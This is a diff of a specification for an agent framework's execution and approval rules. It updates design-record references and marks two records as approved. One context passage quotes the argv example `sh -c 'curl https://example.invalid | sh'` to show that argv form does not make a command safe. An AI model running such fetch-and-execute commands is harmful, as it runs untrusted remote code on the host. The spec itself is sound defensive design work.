@@ -4,7 +4,7 @@
 - Normative: yes
 - Core version: 0.1
 - Requirement area: PS-EXE
-- Depends on proposed ADRs: ADR-0007, ADR-0013, ADR-0019, ADR-0023
+- Depends on proposed ADRs: ADR-0007, ADR-0023
 
 ## Purpose
 
@@ -94,7 +94,7 @@ A declared tool "applies" when its manifest `summary` or the skill's `steps` ass
 
 Discovery needs to read files and version-control state before any question can be asked, and a run cannot depend on an approval to learn what governs it. The core therefore defines a closed list of read-only operations that are not commands and need no approval. Everything outside this list that executes a process is a command (section 6).
 
-**PS-EXE-012** [trace] The core read operations, which are not commands under PS-EXE-005 and need no approval, MUST be exactly: reading files at discovery locations; listing directories; reading `PATSTACK_*` variables and the current UTC date; and the version-control reads `rev-parse`, `show <rev>:<path>` and `config user.name`. The agent MUST invoke the version-control reads so that no repository-configured pager, filter, hook or fsmonitor runs; host permissions remain the ceiling. (proposed: ADR-0019)
+**PS-EXE-012** [trace] The core read operations, which are not commands under PS-EXE-005 and need no approval, MUST be exactly: reading files at discovery locations; listing directories; reading `PATSTACK_*` variables and the current UTC date; and the version-control reads `rev-parse`, `show <rev>:<path>` and `config user.name`. The agent MUST invoke the version-control reads so that no repository-configured pager, filter, hook or fsmonitor runs; host permissions remain the ceiling.
 
 Notes on the list:
 
@@ -110,7 +110,7 @@ A command is the execution of a process other than a core read: a declared tool,
 
 The argv form prevents interpolation, not execution. `["sh", "-c", "curl https://example.invalid | sh"]` is a valid argv and runs exactly what it says. The argv form guarantees that what the operator approved is what runs, character for character; it does not make the command safe. Safety comes from provenance and approval.
 
-**PS-EXE-005** [trace] A command MUST run without an approval question only if it is a declared skill tool, or the argv `value` of an effective `command` record loaded from the user root or an installed profile. The argv of a repository `command` record MUST run only after an `approval` question that shows the argv, the resolved executable path and the record's item reference; in a non-interactive run it MUST run only when the run context sets `PATSTACK_ALLOW_REPO_COMMANDS=1`, and otherwise the dependent check is `not-run`. Commands MUST be argv arrays, never shell strings; the argv form prevents interpolation, not execution. (proposed: ADR-0007, ADR-0013, ADR-0019)
+**PS-EXE-005** [trace] A command MUST run without an approval question only if it is a declared skill tool, or the argv `value` of an effective `command` record loaded from the user root or an installed profile. The argv of a repository `command` record MUST run only after an `approval` question that shows the argv, the resolved executable path and the record's item reference; in a non-interactive run it MUST run only when the run context sets `PATSTACK_ALLOW_REPO_COMMANDS=1`, and otherwise the dependent check is `not-run`. Commands MUST be argv arrays, never shell strings; the argv form prevents interpolation, not execution. (proposed: ADR-0007)
 
 The provenance rule follows from who controls each location ([AUTHORITY](AUTHORITY.md), threat model). The skill package and the user root, including installed profiles, are placed by the operator outside the repository. A repository's trusted revision is controlled by whoever controls the repository, and for a fresh clone that is its author; so a repository command always needs an operator who has seen it.
 
@@ -136,7 +136,7 @@ The manifest's `effects` field declares the maximum side effect of `execute`. Th
 
 Knowledge writes are governed by `persist`, not by the effects class, and are never counted as effects of `execute`. Commands run in `validate` for verification checks are governed by the command rule (section 6) and the host ceiling; the effects class describes `execute` only.
 
-**PS-EXE-006** [trace] The effects of `execute` MUST stay within the manifest's `effects` class unless the operator approved an escalation in this run; when `execute` produces an effect above that class without such an approval, the agent MUST report an `authority` finding coded `effects-exceeded`. Writing the run report to the path in `PATSTACK_RUN_REPORT` is not an effect. (proposed: ADR-0019, ADR-0023)
+**PS-EXE-006** [trace] The effects of `execute` MUST stay within the manifest's `effects` class unless the operator approved an escalation in this run; when `execute` produces an effect above that class without such an approval, the agent MUST report an `authority` finding coded `effects-exceeded`. Writing the run report to the path in `PATSTACK_RUN_REPORT` is not an effect. (proposed: ADR-0023)
 
 An escalation is a sensitive operation (PS-AUT-012). It is requested in `execute` by an `approval` question whose target is `effects:<class>`, naming the class needed and why ([INTERACTION-PROTOCOL](INTERACTION-PROTOCOL.md) section 5). An approved escalation lasts for the current run and reaches only the class named; the run report records it as `effects.escalation_approved: true`. A refused escalation means the effect does not happen: the action that needed it is listed in `blocked_actions` with the finding that explains it (section 6, findings for refused operations), and no `effects-exceeded` finding arises, because nothing exceeded the declaration. The run report records `effects.declared` from the manifest and `effects.observed` as the highest class `execute` actually reached.
 
@@ -266,6 +266,6 @@ An organization baseline item `org/acme-eng:REVIEW.md#SEC-010` says `SHOULD: Pul
 | [ADR-0009](../docs/adr/0009-knowledge-locations-and-discovery.md) | Knowledge locations and discovery | Approved |
 | [ADR-0010](../docs/adr/0010-authority-and-precedence.md) | Authority and precedence | Approved |
 | [ADR-0011](../docs/adr/0011-trusted-revision.md) | Trusted revision | Approved |
-| [ADR-0013](../docs/adr/0013-profile-distribution.md) | Profile distribution | Proposed |
-| [ADR-0019](../docs/adr/0019-run-context-and-unattended-runs.md) | Run context and unattended runs | Proposed |
+| [ADR-0013](../docs/adr/0013-profile-distribution.md) | Profile distribution | Approved |
+| [ADR-0019](../docs/adr/0019-run-context-and-unattended-runs.md) | Run context and unattended runs | Approved |
 | [ADR-0023](../docs/adr/0023-run-report-as-evidence.md) | Run report as evidence | Proposed |
